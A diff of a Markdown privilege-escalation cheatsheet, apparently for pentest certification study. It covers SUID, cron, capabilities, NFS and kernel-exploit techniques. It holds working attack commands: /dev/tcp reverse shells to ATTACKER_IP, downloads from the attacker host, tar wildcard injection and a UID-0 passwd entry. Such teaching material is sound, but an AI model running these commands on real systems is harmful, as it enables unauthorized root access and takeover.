-|A **bare command name**, no slash — e.g. `greetings`, `backup`, `id`|`system()` resolves it through **`$PATH`**|**PATH hijack** — plant your own copy earlier in `$PATH` (see §5)|
-|A **bare name that also exists as a writable file next to the binary** — e.g. a `greetings` file in the same dir you can write|It runs that local file|**Overwrite the callee** with your payload|
-|A **full absolute path** — e.g. `/usr/bin/backup`, `/opt/app/run.sh`|It runs exactly that file|Vector **only if you can write it** (`ls -la` the path); otherwise check args / `LD_*` / move on|
-
-Confirm which case you're in before choosing:
-
-```bash
-strings /home/user/welcome | grep -i greet     # is the name bare, or a full /path?
-strings /home/user/welcome | grep -i /home     # any absolute path baked in?
-ls -la /home/user/greetings                     # is the callee writable / next to the binary?
-```
+|A **bare name**, no slash — e.g. `greetings`|resolved through **`$PATH`**|**Case A — PATH hijack**|
+|A bare name that **also exists as a writable file next to the binary**|runs that local file|**Case B — overwrite the callee**|
+|A **full absolute path** — e.g. `/opt/app/run.sh`|runs exactly that file|**Case C — only if you can write it** (`ls -la` it)|
+|No command at all, but it's a **file tool** (nano, cp, tee, dd…)|reads/writes files as root|**Case D — read shadow / write passwd**|
 
 #### Step 4 — Exploit the case you found.
 
-**Case A — bare name → PATH hijack.** Put a writable dir first in `$PATH`, drop a fake with the exact name `strings` showed:
+**Case A — bare name → PATH hijack.**
 
 ```bash
 cd /tmp
 echo '/bin/bash -p' > greetings          # name = the exact string from `strings`
 chmod +x greetings
-export PATH=/tmp:$PATH                    # YOUR dir first, so it's found before the real one
-/home/user/welcome                        # SUID-root calls greetings → finds yours → root
-id                                        # expect uid=0(root)
+export PATH=/tmp:$PATH                    # YOUR dir first
+/home/user/welcome                        # SUID-root calls greetings → finds yours
+id                                        # uid=0(root)
 ```
 
-**Case B — it runs a writable file next to it → overwrite that file.** Simpler and doesn't touch `$PATH`; this is what works when the real callee sits right beside the SUID binary:
+**Case B — writable callee next to it → overwrite it.**
 
 ```bash
 cd /home/user
-cp /bin/bash greetings                    # replace the real callee with a copy of bash
-# — or, to force privileges explicitly, use a wrapper instead of a bare bash copy:
 printf '#!/bin/bash\n/bin/bash -p\n' > greetings && chmod +x greetings
-./welcome                                 # SUID-root runs greetings → your bash → root
-id                                        # expect uid=0(root)
+./welcome
+id
 ```
 
-> **Why one method can work where the other seems to fail:** if the binary finds a **local** `greetings` next to itself (Case B) before your `$PATH` entry is ever consulted, editing `$PATH` alone won't matter — you have to overwrite the local file. Conversely, if there is no local copy, PATH hijack is the move. When unsure, do the `strings … | grep /home` and `ls -la` checks above; if it's ambiguous, **overwriting the local callee is the more reliable of the two.**
+> **Why one method can work where the other seems to fail:** if the binary runs a **local** `greetings` (Case B), editing `$PATH` doesn't matter. If there's no local copy, PATH hijack is the move. When unsure, **overwriting the local callee is the more reliable of the two.**
 
-**Path 2 — read/write as root instead of popping a shell.** If the SUID binary is a _file tool_ (nano, cp, tee, dd, cat…) rather than something that spawns a shell, use it to read or write a root-only file:
+**Case C — absolute path you can write.** Overwrite that file with the same `printf` wrapper as Case B.
+
+**Case D — file tool → read or write as root instead of popping a shell.**
 
 ```bash
 # READ a hash to crack offline
-nano /etc/shadow                          # copy the root hash out → crack (see below)
+./nano /etc/shadow                        # copy root's hash out
 
-# WRITE a brand-new UID-0 user into /etc/passwd
-openssl passwd -1 -salt X pass123         # generate a crypt hash
-# append this line to /etc/passwd  (UID/GID 0 = root):
-#   hacker:$1$X$<hash>:0:0:root:/root:/bin/bash
-su hacker                                  # password: pass123 → id → uid=0
-```
-
-```bash
-# ── ATTACKER MACHINE — crack a dumped /etc/shadow ─────────────
-unshadow passwd.txt shadow.txt > hashes.txt
-john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt   # (see [[11-CHEATSHEETS/johntheripper]])
-hashcat -m 1800 hashes.txt /usr/share/wordlists/rockyou.txt   # 1800 = sha512crypt
+# WRITE a UID-0 user into /etc/passwd (see §3.6)
 ```
 
 #### The two things people get wrong on SUID
 
-> **`-p`, every time.** `bash` and `dash` **drop privileges** when the real UID ≠ effective UID (exactly the SUID situation) unless you pass `-p`. Without it you'll get your own `uid=1000` back and think the exploit failed. `sh -p`, `bash -p`, and `/bin/bash -p` all preserve the elevated euid — that's why every GTFOBins suid one-liner has it.
+> **`-p`, every time.** `bash`/`dash` **drop privileges** when real UID ≠ effective UID (exactly the SUID situation) unless you pass `-p`. Without it you'll get your own `uid=1000` back and think the exploit failed.
 
-> **`uid=0(root)` is the win — read `id` correctly.** After exploiting you may see `uid=0(root) gid=1000(user) groups=1000(user)` and a prompt that still says `[user@host]`. That **is** root — `uid=0` is all that matters; the group and the cosmetic prompt don't change it. If a later command still says "permission denied" despite `uid=0`, spawn a clean shell with `/bin/bash -p` and re-check `id`.
+> **`uid=0(root)` is the win.** You may see `uid=0(root) gid=1000(user)` and a prompt that still says your username. That **is** root — `uid=0` is what matters. If something still says "permission denied", spawn a clean `/bin/bash -p` and re-check `id`.
 
-> **[WORKED EXAMPLE — the `welcome` / `greetings` pattern.** A SUID-root `welcome` in `/home/user`; `strings welcome` shows the imports `setuid` + `system` and the bare string `greetings` (no path), with a real root-owned `greetings` sitting in the same dir. That's simultaneously Case A and Case B. Both land root: PATH-hijack a `/tmp/greetings` **or** `cp /bin/bash /home/user/greetings` then `./welcome`. Result: `uid=0(root)` → `cat /root/flag.txt`.]
+> **[WORKED EXAMPLE] The `welcome` / `greetings` pattern.** A SUID-root `welcome` in `/home/user`; `strings welcome` shows `setuid` + `system` and the bare string `greetings`, with a root-owned `greetings` in the same dir. That's both Case A and Case B — either PATH-hijack `/tmp/greetings` **or** overwrite `/home/user/greetings`, then `./welcome` → `uid=0(root)` → `cat /root/flag.txt`.
+
+#### PATH hijacking — the idea behind Case A
+
+`$PATH` is the list of folders the shell searches, in order, when a command is given **without** a full path (`greetings` instead of `/usr/bin/greetings`). If a root-run program calls a bare name, putting **your** folder first in `$PATH` makes it run **your** file. This works for SUID binaries; it usually does **not** work for sudo-run scripts (sudo resets `$PATH` — see §3.2 `secure_path`).
+
+```bash
+strings /path/suid | grep -v "^/" | grep -v lib   # look for bare names like 'backup'
+```
+
+#### Default SUID / capability set — ignore these
+
+> **[FIELD NOTE] Ignore the DEFAULT SUID/caps set.** Standard SUID (safe): `passwd, sudo, su, mount, umount, chsh, chfn, newgrp, gpasswd, fusermount3, ssh-keysign, polkit-agent-helper-1, dbus-daemon-launch-helper`, anything under `/snap/`. (`pkexec` is standard too — but check for **PwnKit / CVE-2021-4034**.) Standard caps (safe): `ping`/`mtr-packet` (`cap_net_raw`), `gst-ptp-helper`, `snap-confine`. **Only investigate** non-standard names in `/home`, `/opt`, `/usr/local/bin`, or binaries you don't recognise — and only `cap_setuid` / `cap_dac_*` with `+ep`.
+
+#### SUID triage — at a glance
+
+```
+find / -perm -4000          → any NON-standard binary?
+   │
+   ├─ standard set (passwd, su, mount…)          → ignore
+   ├─ known tool (vim, find, nmap, cp, python…)  → GTFOBins "suid" → run with -p → root
+   ├─ file tool (nano/cp/tee/dd)                 → read /etc/shadow  OR  write a UID-0 line to /etc/passwd
+   └─ custom / unknown → strings <bin> | grep -iE 'system|exec|setuid|/bin|sh'
+          ├─ bare name, no slash             → Case A: PATH hijack
+          ├─ writable file next to binary    → Case B: overwrite the callee
+          ├─ absolute path you CAN write     → Case C: overwrite it
+          └─ absolute path you CANNOT write  → check args / LD_PRELOAD / move on
+```
 
 ---
 
-### 3. Cron Abuse
+### 3.4 Capabilities
 
-System-wide cron jobs often run as root. A root cron running a script you can modify — or referencing a script that doesn't exist yet — is a hijack.
+**Check:** `getcap -r / 2>/dev/null` · **Vulnerable if:** a binary has `cap_setuid`, `cap_dac_override` or `cap_dac_read_search` with `+ep` (`+ep` = the capability is active when the program runs).
 
-```bash
-# ── TARGET MACHINE — writable script ──────────────────────────
-ls -la /path/script.sh                           # writable? (incl. GROUP write — see field note)
-echo 'cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' >> /path/script.sh
-# wait one interval, then:
-/tmp/rootbash -p                                 # -p CRITICAL — preserves euid=0
-```
-
-```bash
-# ── TARGET MACHINE — missing script (cron calls it with no full path) ──
-grep "^PATH" /etc/crontab                         # find a writable dir in PATH
-cat > /home/user/antivirus.sh << 'EOF'
-#!/bin/bash
-bash -c "bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1"
-EOF
-chmod +x /home/user/antivirus.sh                 # start `nc -lvnp 4444` on attacker first
-```
-
-> **[FIELD NOTE] Canary first — confirm you're editing the file root RUNS:**
-> 
-> ```bash
-> echo 'touch /tmp/canary_$(date +%s)' >> /path/script.sh
-> # wait one interval — no /tmp/canary_* appeared? → wrong copy → use pspy to find the real path
-> ```
-
----
-
-### 4. systemd Timer / Service Abuse
-
-The modern replacement for cron — and a vector the classic checklists miss. Two sub-cases that behave **very differently**:
-
-- **Timer or cron that RE-EXECUTES a script each run** → edit the script; it fires on the next tick. **Easy — prefer this.** (e.g. a `health_report.sh` run every 60s by a timer, group-writable → append the SUID-bash payload → `/tmp/rootbash -p`.)
-- **Long-running `Type=simple` daemon (`while true`)** → the process holds the OLD code in memory and will **not** re-read your edit. It needs a restart — but `systemctl restart <svc>` as non-root triggers a **polkit password prompt you can't satisfy**, and you can't `kill` a root PID. So a world-writable _daemon_ script is often **not** trivially exploitable. Only viable if `Restart=always` **and** you can make it exit.
-
-```bash
-# ── TARGET MACHINE — find the real script, then abuse it ──────
-systemctl list-timers --all
-systemctl cat <unit>.service      # ExecStart= is the exact path root runs
-
-# Payload — append to the writable, RE-EXECUTED script:
-echo 'cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' >> script.sh   # → /tmp/rootbash -p
-# or a reverse shell (wrap /dev/tcp in bash -c!):
-echo 'bash -c "bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1"' >> script.sh
-```
-
-> **`/tmp` mounted `noexec`?** The SUID-bash-in-`/tmp` trick won't run (`mount | grep /tmp` to check). Use the reverse-shell payload instead, or drop `rootbash` somewhere executable.
-
----
-
-### 5. PATH Hijacking
-
-A SUID binary (or root script) that calls another program **without a full path** searches `$PATH` in order. Put a writable dir first, plant a fake binary, and it runs as root. (This is **Case A** of the SUID triage in §2 — use it when `strings` shows a bare command name and there is no writable local copy to overwrite.)
-
-```bash
-# ── TARGET MACHINE ────────────────────────────────────────────
-strings /path/suid | grep -v "^/" | grep -v lib   # sees e.g. 'backup' with no leading /
-export PATH=/tmp:$PATH
-echo '/bin/bash -p' > /tmp/backup && chmod +x /tmp/backup
-./suid                                             # runs your /tmp/backup as root → whoami
-```
-
-> The `-p` on bash matters — without it bash drops privileges on an EUID/UID mismatch; `-p` preserves the SUID root.
-
----
-
-### 6. Capabilities
-
-Capabilities grant specific root-like powers without full root, and are **invisible to `find -perm -u=s`** — `getcap` is a separate check.
+Capabilities grant specific root powers without full root. They're **invisible to the SUID search** — `getcap` is a separate check.
 
 ```bash
 # ── TARGET MACHINE ────────────────────────────────────────────
@@ -516,137 +378,354 @@ python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 # other binaries → GTFOBins "capabilities" filter
 ```
 
-|Capability|What It Allows|
+|Capability|What it allows|
 |---|---|
-|`cap_setuid`|Change UID to root → instant root|
-|`cap_dac_read_search`|Read any file (e.g. `/etc/shadow`) — bypass read perms|
-|`cap_dac_override`|Bypass file read/write/execute permission checks|
+|`cap_setuid`|Change UID to 0 → instant root|
+|`cap_dac_read_search`|Read any file (e.g. `/etc/shadow`)|
+|`cap_dac_override`|Bypass read/write/execute permission checks|
 |`cap_sys_admin`|Many admin operations — very powerful|
 
 ---
 
-### 7. NFS (no_root_squash)
+### 3.5 Scheduled Jobs — cron, systemd timers, pspy
 
-An NFS share exported with `no_root_squash` trusts root on the **attacker** as root on the share — so you create a SUID-root binary there and run it on the target.
+**Check:** the cron/timer commands below + **pspy** · **Vulnerable if:** a job runs as **root** and you can **write** to the script it runs (or to its folder, or to cron's own files), or it calls something without a full path, or uses a wildcard (`*`).
 
-```bash
-# ── TARGET MACHINE — check the export ─────────────────────────
-cat /etc/exports                  # look for no_root_squash on a writable share
+**cron** is Linux's task scheduler: it runs commands at set times (every minute, nightly…). **systemd timers** are the modern equivalent. If root's scheduled job runs a file you can edit, root runs your code on the next tick.
 
-# ── ATTACKER MACHINE (as root) — build the SUID payload ───────
-showmount -e <target_ip>
-mkdir /tmp/nfs && mount -o rw <target_ip>:/tmp /tmp/nfs && cd /tmp/nfs
-printf 'int main(){setgid(0);setuid(0);system("/bin/bash");}' > x.c
-gcc x.c -o x -w -static && chmod +s x             # root-owned SUID binary
-
-# ── TARGET MACHINE — run it ───────────────────────────────────
-/tmp/x                                            # runs as root → whoami
-```
-
----
-
-### 8. Kernel / Public Exploits — LAST RESORT
-
-Misconfig privesc abuses software that works as designed but was set up poorly. Public exploits abuse a **bug in the software itself** (a CVE with published PoC code).
-
-```bash
-# ── ATTACKER MACHINE ──────────────────────────────────────────
-searchsploit linux kernel <ver>   # or: searchsploit pkexec  → PwnKit
-searchsploit -m exploits/linux/local/12345.c    # copy it locally, then READ it
-
-# Common kernel/local exploits worth knowing:
-# DirtyCOW   CVE-2016-5195  (kernel < 4.8.3)
-# PwnKit     CVE-2021-4034  (polkit pkexec — extremely widespread)
-# DirtyPipe  CVE-2022-0847  (kernel 5.8–5.16.11)
-```
-
-```bash
-# ── TARGET MACHINE — transfer, compile, run ───────────────────
-wget http://ATTACKER_IP/exploit.c -O /tmp/e.c
-which gcc                                         # compiler present?
-gcc /tmp/e.c -o /tmp/e -w -static && /tmp/e       # -static avoids library issues
-```
-
-> **READ before running — kernel LPE can crash the box.** Version match ≠ exploitable (back-patched, module off, wrong arch). Exhaust vectors 1–7 first.
-
----
-
-## pspy — Watching Scheduled / Hidden Processes
-
-Automated tools capture a **snapshot**; they miss short-lived jobs that start and exit between polls. pspy sets `inotify` watches and scans `/proc` the instant activity fires, so it catches even millisecond-long root processes — and shows the **exact path** root runs (so you don't edit the wrong copy).
-
-**Run it when:** the crontab is empty but something's clearly scheduled, the scheduler is a **systemd timer**, or linpeas hints at cron without naming the job.
+#### Check — find the jobs
 
 ```bash
 # ── TARGET MACHINE ────────────────────────────────────────────
-wget http://ATTACKER_IP/pspy64 -O /tmp/pspy64 && chmod +x /tmp/pspy64
-/tmp/pspy64                       # watch 2–5 min; UID=0 = root
+cat /etc/crontab
+ls -la /etc/cron.d/ /etc/cron.hourly/ /etc/cron.daily/ /etc/cron.weekly/
+ls -la /var/spool/cron/crontabs/ 2>/dev/null
+crontab -l
+for f in /etc/cron.d/*; do echo "== $f =="; cat "$f"; done
+
+# ── SYSTEMD TIMERS — scheduled jobs NOT in cron ───────────────
+systemctl list-timers --all
+systemctl cat <unit>.service    # read ExecStart= → the REAL path root runs
+```
+
+**Reading a cron line:** `* * * * * root /home/john/backup.sh` → runs `backup.sh` as **root** every minute. Fields are `min hour day month weekday USER COMMAND`. (Per-user crontabs in `/var/spool/cron/crontabs/` have **no** USER field — they run as the file's owner.)
+
+> **[FIELD NOTE] Empty crontab ≠ no scheduled job.** If a file or log updates on a schedule but the crontabs are empty, it's almost certainly a **systemd timer** or a long-running service. Run `systemctl list-timers --all` **and** pspy. The unit's `ExecStart=` gives the exact script path — which may differ from a same-named copy elsewhere, so don't edit the wrong file.
+
+#### pspy — catch jobs you can't see in any file
+
+Snapshot tools miss short-lived jobs that start and exit between polls. pspy watches `/proc` and filesystem events, so it catches millisecond-long root processes and shows the **exact path** root runs.
+
+**Run it when:** crontab is empty but something is clearly scheduled, the scheduler is a systemd timer, or linpeas hints at cron without naming the job.
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+chmod +x /tmp/pspy64 && /tmp/pspy64     # watch 2–5 min; UID=0 = root
 # CMD: UID=0 PID=1937 | /bin/bash /opt/monitoring/health_report.sh   ← real path + interval
 ```
 
-Once you spot a `UID=0` process running a script, `ls -la` it. Writable (including group-writable)? Append the SUID-bash or reverse-shell payload and wait for the next run. Use the **canary** trick above to confirm you edited the copy that actually runs.
+Spotted a `UID=0` script? `ls -la` it. Writable (incl. group-writable) → append payload → wait → use the canary trick to confirm.
 
----
+#### Exploit
 
-## Quick Reference — Run in This Order
+There are two ways to abuse scheduled jobs: **add your own job**, or **trick an existing one into running your code**.
+
+##### A — Add a new job (write access to cron's own files)
+
+If you can write to any of these, you can tell cron to run anything as root:
+
+|Location|Line format|
+|---|---|
+|`/etc/crontab`|`* * * * * root <command>` (has a USER field)|
+|`/etc/cron.d/<file>`|same format as `/etc/crontab`|
+|`/var/spool/cron/crontabs/root`|`* * * * * <command>` (no USER field — runs as root)|
 
 ```bash
 # ── TARGET MACHINE ────────────────────────────────────────────
-id                                          # 1. Groups? docker/lxd/disk = instant root
-sudo -l                                     # 2. NOPASSWD? → GTFOBins (sudo)
-find / -type f -perm -04000 -ls 2>/dev/null # 3. SUID? → GTFOBins (suid) / strings triage
-getcap -r / 2>/dev/null                     # 4. Capabilities? → GTFOBins (capabilities)
-cat /etc/crontab; ls -la /etc/cron.d/       # 5. Root cron on writable/missing script?
-systemctl list-timers --all                 # 6. Systemd timers (jobs NOT in cron)
-uname -a                                    # 7. Kernel → searchsploit (last resort)
-cat /etc/passwd; cat ~/.bash_history        # 8. Users? Passwords in history?
-env; echo $PATH                             # 9. Writable PATH dirs?
-cat /etc/exports 2>/dev/null                # 10. NFS no_root_squash?
-ls -la /opt /var/www /home                   # 11. Non-standard scripts/files?
-# 12. In parallel: /tmp/linpeas.sh | tee /tmp/lp.txt   ·   /tmp/pspy64
+ls -la /etc/crontab /etc/cron.d /var/spool/cron/crontabs/ 2>/dev/null   # anything writable?
+echo '* * * * * root bash -c "bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1"' >> /etc/crontab
+# start `nc -lvnp 4444` on the attacker first, then wait up to a minute
+```
+
+> **If your job never fires:** some cron builds (e.g. Debian's) **refuse files** that aren't root-owned or that are group/world-writable — a file _you_ create in `/etc/cron.d/` will be owned by you and silently ignored. Appending to an existing root-owned file works better; failing that, use 4b.
+
+##### B — Hijack an existing job — writable script
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+ls -la /path/script.sh                           # writable? (incl. GROUP write)
+echo 'cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' >> /path/script.sh
+# wait one interval, then:
+/tmp/rootbash -p                                 # -p is CRITICAL
+```
+
+##### C — Hijack an existing job — missing script / no full path
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+grep "^PATH" /etc/crontab                        # cron's own PATH — any dir you can write?
+cat > /home/user/antivirus.sh << 'EOF'
+#!/bin/bash
+bash -c "bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1"
+EOF
+chmod +x /home/user/antivirus.sh                 # start `nc -lvnp 4444` first
+```
+
+##### D — Wildcard injection (`tar *`)
+
+A root job running `tar czf backup.tgz *` in a dir you can write: filenames starting with `--` become tar **options**.
+
+```bash
+# ── TARGET MACHINE — inside the directory tar runs in ─────────
+echo 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash' > shell.sh
+touch -- "--checkpoint=1"
+touch -- "--checkpoint-action=exec=sh shell.sh"
+# wait for the job → /tmp/rootbash -p
+```
+
+> **[FIELD NOTE] Canary first — confirm you're editing the file root RUNS:**
+> 
+> ```bash
+> echo 'touch /tmp/canary_$(date +%s)' >> /path/script.sh
+> # no /tmp/canary_* after one interval? → wrong copy → use pspy to find the real path
+> ```
+
+#### systemd timers vs long-running services
+
+The modern replacement for cron — and a vector old checklists miss. Two cases that behave **very differently**:
+
+- **Timer that RE-EXECUTES a script each run** → edit the script; it fires on the next tick. **Easy — prefer this.**
+- **Long-running `Type=simple` daemon (`while true`)** → the process holds the OLD code in memory and won't re-read your edit. Restarting it as non-root hits a polkit password prompt, and you can't `kill` a root PID. Usually **not** exploitable unless `Restart=always` and you can make it exit.
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+systemctl list-timers --all
+systemctl cat <unit>.service      # ExecStart= is the exact path root runs
+echo 'cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' >> script.sh   # → /tmp/rootbash -p
+```
+
+> **`/tmp` mounted `noexec`?** (`mount | grep /tmp`) The SUID-bash-in-`/tmp` trick won't run. Use a reverse-shell payload, or write `rootbash` to `/dev/shm` or a home dir.
+
+#### Gotchas
+
+> **[FIELD NOTE] Group-writable counts.** `-rwxrwxr-- root:devops` is writable by anyone in `devops` — check `id`. A group-writable root script is the actual vector on many boxes and is easy to miss if you only look for `rwxrwxrwx`.
+
+> **[FIELD NOTE] Stock `sessionclean` is NOT a vector.** The Debian/Ubuntu PHP session-cleanup cron is safe as shipped. Only a _modified_ copy is exploitable.
+
+---
+
+### 3.6 Writable `/etc/passwd` / readable `/etc/shadow`
+
+**Check:** `ls -la /etc/passwd /etc/shadow` · **Vulnerable if:** `/etc/passwd` is writable by you, `/etc/shadow` is readable, or a sudo/SUID file tool (§3.2 / §3.3) can write or read them.
+
+> **How these files work:** `/etc/passwd` lists every account, one per line: `name:x:UID:GID:comment:home:shell`. The `x` means "the password hash is in `/etc/shadow`" (root-only). **UID 0 = root**, whatever the name. If a hash is written in place of the `x`, Linux uses it — that's why a writable `/etc/passwd` gives root.
+
+The exploit: add a second account with **UID 0** and a password you choose.
+
+```bash
+# ── ATTACKER or TARGET ────────────────────────────────────────
+openssl passwd -1 -salt X pass123        # → $1$X$...
+
+# ── TARGET MACHINE ────────────────────────────────────────────
+echo 'hacker:$1$X$<hash>:0:0:root:/root:/bin/bash' >> /etc/passwd   # UID 0 = root
+su hacker                                 # password: pass123 → id → uid=0
+```
+
+Readable `/etc/shadow` instead? Copy it out and crack it → [[credentials]].
+
+---
+
+### 3.7 Credentials & SSH Keys
+
+**Check:** history files, configs, linpeas' password sections, `~/.ssh/` · **Vulnerable if:** you find a password or a readable private key.
+
+Not an exploit — just reading what's lying around. Config files (`config.php`, `.env`, `wp-config.php`), logs and history files are the usual places; linpeas has dedicated sections that search them for you.
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+grep -a -iA3 "password" /tmp/lp.txt          # linpeas already searched configs/logs for you
+# e.g. /var/www/html/config.php: $conn = new mysqli(localhost, 'db_user', 'password123');
+
+su -                                         # try every found password against root…
+su <user>                                    # …and every real user (needs a TTY)
+sudo -l                                      # …and as a sudo password
+```
+
+- **Password reuse is the norm** — a DB password is frequently also a system user's (or root's) password. Try it everywhere, including SSH from your box.
+- **Readable private key** (`/home/*/.ssh/id_rsa`, `/root/.ssh/id_rsa`) → copy it to your box, `chmod 600`, `ssh -i`. Full workflow → [[ssh]].
+- Where to hunt and how to crack what you find → [[credentials]].
+
+---
+
+### 3.8 NFS (`no_root_squash`)
+
+**Check:** `cat /etc/exports` (on the target) or `showmount -e <target>` (from your box) · **Vulnerable if:** an export has `no_root_squash` and you can mount it from your machine as root. More NFS enumeration → [[enumeration]] (NFS section).
+
+An NFS export with `no_root_squash` treats root on **your** machine as root on the share. Create a SUID-root binary in the share from your box, then run it on the target.
+
+```bash
+# ── TARGET MACHINE — check the exports ────────────────────────
+cat /etc/exports                  # e.g. /tmp *(rw,no_root_squash)
+
+# ── ATTACKER MACHINE (as root) ────────────────────────────────
+showmount -e <target_ip>
+mkdir /tmp/nfs && mount -o rw <target_ip>:/tmp /tmp/nfs   # use the exported path you found
+cat > /tmp/nfs/x.c << 'EOF'
+#include <unistd.h>
+#include <stdlib.h>
+int main(){ setgid(0); setuid(0); system("/bin/bash -p"); return 0; }
+EOF
+gcc /tmp/nfs/x.c -o /tmp/nfs/x -static && chmod +s /tmp/nfs/x
+
+# ── TARGET MACHINE ────────────────────────────────────────────
+/tmp/x                            # → id → uid=0(root)
+```
+
+> `-static` avoids "GLIBC version not found" errors when your Kali libc is newer than the target's.
+
+---
+
+### 3.9 Kernel / Public Exploits — LAST RESORT
+
+**Check:** `uname -r`, `cat /etc/os-release`, LES / linpeas · **Vulnerable if:** a CVE matches the exact kernel/package version **and** its requirements — try only after §3.1–3.8.
+
+Misconfiguration privesc abuses software set up poorly. Public exploits abuse a **bug in the software itself** (a CVE with published PoC).
+
+```bash
+# ── ATTACKER MACHINE ──────────────────────────────────────────
+searchsploit linux kernel <ver>
+searchsploit -m <path>            # copy it locally, then READ it
+
+# Worth knowing:
+#   PwnKit     CVE-2021-4034  polkit pkexec — extremely widespread
+#   DirtyPipe  CVE-2022-0847  kernel 5.8 – 5.16.11
+#   DirtyCOW   CVE-2016-5195  kernel < 4.8.3
+
+# ── TARGET MACHINE ────────────────────────────────────────────
+which gcc                         # compiler present? if not, compile on attacker (-static)
+gcc /tmp/e.c -o /tmp/e -static && /tmp/e
+```
+
+> **READ before running — kernel exploits can crash the box.** A version match ≠ exploitable (back-ported patches, module disabled, wrong arch). Exhaust §3.1–3.8 first.
+
+---
+
+## 4. Situational Awareness — know the box
+
+Not vectors themselves, but they tell you who's here, what runs, and where to look next.
+
+### Users & groups
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+id                              # ← MOST IMPORTANT — groups map straight to attack paths
+id <otheruser>
+sudo -l                         # what can I run as root?
+
+env                             # creds / API keys / odd PATH entries
+cat ~/.bash_history ~/.zsh_history 2>/dev/null
+cat /home/*/.bash_history 2>/dev/null
+
+cat /etc/passwd | grep -vE "nologin|false" | cut -d: -f1   # real (login) users only
+cat /etc/shadow 2>/dev/null     # normally root-only — always try
+ls -la /home/*/ /root 2>/dev/null
+find / -name id_rsa -o -name authorized_keys 2>/dev/null
+```
+
+> **App-admin ≠ system-root.** A database row or web login with `role=admin` means nothing at the OS level. Keep the two buckets separate. **`sudo -l` asking for a password you don't have = that path is closed.** Don't guess.
+
+### Operating system & processes
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+hostname                        # role hint (db01, web-prod…)
+uname -a; cat /proc/version     # kernel → searchsploit (last resort)
+cat /etc/os-release             # distro / version
+dpkg -l | grep -iE "sudo|php|apache|nginx|mysql"    # vulnerable versions (rpm -qa on RHEL)
+ps aux; ps axjf                 # root processes running scripts (axjf = tree view)
+```
+
+### Network
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+ip a; ip route                  # extra interfaces = pivot; docker0 = containers present
+ss -tulpn                       # listening ports (netstat -tulpn on older boxes)
+cat /etc/hosts /etc/resolv.conf # internal hostnames / DNS (AD hint → [[0.0 index]])
+ip neigh                        # recently contacted hosts = pivot candidates
+```
+
+> **Services bound to 127.0.0.1** (DB, redis, admin panel) aren't reachable from outside — but you're inside. Default creds and unauthenticated access are common. Port-forward to reach them from your box → [[pivoting]].
+
+### Writable files & secrets
+
+```bash
+# ── TARGET MACHINE ────────────────────────────────────────────
+# WRITABLE things root might run or read (skip pseudo-filesystems)
+find / -writable -type f 2>/dev/null | grep -vE "^/(proc|sys|run|dev|tmp)"
+find / -writable -type d 2>/dev/null | grep -vE "^/(proc|sys|run|dev|tmp)"
+
+# SECRETS — non-standard scripts and configs live in /opt and /var/www
+ls -la /opt/ /var/www/html/ /home/
+find / \( -name "*.conf" -o -name ".env" -o -name "*.bak" \) 2>/dev/null
+find / -name "config.php" 2>/dev/null | xargs grep -iE "pass|secret" 2>/dev/null
+
+# recently modified / large files
+find / -mmin -10 -type f 2>/dev/null | grep -vE "^/(proc|sys)"
+```
+
+> **Always:** `2>/dev/null` on `find` (permission errors bury the output) and `ls -la`, not `ls` (dotfiles like `.env` are hidden otherwise). Wrap `-o` conditions in `\( … \)` so they combine with other filters correctly.
+
+---
+
+## 5. Reference
+
+### GTFOBins — which filter to use
+
+[gtfobins.github.io](https://gtfobins.github.io/) — search the binary's name, then click the filter that matches **how you found it**:
+
+|Filter|Use when the binary came from…|
+|---|---|
+|`sudo`|`sudo -l`|
+|`suid`|`find … -perm -4000`|
+|`capabilities`|`getcap -r /`|
+|`file-read`|you can only read files (grab `/etc/shadow`)|
+|`file-write`|you can only write files (add a root user to `/etc/passwd`)|
+|`shell`|the binary can spawn a shell|
+
+```bash
+# ── TARGET MACHINE — common one-liners ────────────────────────
+# sudo
+sudo vim -c ':!/bin/bash'
+sudo find . -exec /bin/bash \; -quit
+sudo awk 'BEGIN {system("/bin/bash")}'
+sudo less /etc/passwd            # then type: !bash
+sudo env /bin/bash
+
+# SUID (note the -p — preserves euid=root)
+./find . -exec /bin/sh -p \; -quit
+./env /bin/sh -p
+python3 -c 'import os; os.execl("/bin/sh","sh","-p")'
+
+# capabilities (cap_setuid)
+python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
 ```
 
 ---
 
-## SUID Triage — At a Glance
-
-```
-find / -perm -u=s          → any NON-standard binary?
-   │
-   ├─ standard set (passwd, su, mount…)          → ignore, move on
-   │
-   ├─ known tool (vim, find, nmap, cp, python…)  → GTFOBins "suid" → run with -p → root
-   │
-   └─ custom / unknown  → strings <binary> | grep -iE 'system|exec|setuid|/bin|sh'
-          │
-          ├─ bare command name, no slash          → PATH hijack (§5)
-          │        export PATH=/tmp:$PATH; echo '/bin/bash -p' > /tmp/NAME; chmod +x; ./suid
-          │
-          ├─ writable file next to the binary     → overwrite the callee
-          │        cp /bin/bash ./NAME   (or wrapper: printf '#!/bin/bash\n/bin/bash -p\n')
-          │
-          ├─ absolute path you CAN write          → overwrite that file
-          │
-          └─ absolute path you CANNOT write       → check args / LD_PRELOAD / LD_LIBRARY_PATH / move on
-
-   file tool (nano/cp/tee/dd) instead of a shell  → read /etc/shadow  OR  write UID-0 line into /etc/passwd
-```
-
----
-
-## eJPT Tips
+## 6. Exam Tips (CPTS / OSCP)
 
 - **`id` then `sudo -l` first.** A group (docker/lxd/disk) or a NOPASSWD entry ends many boxes in two minutes.
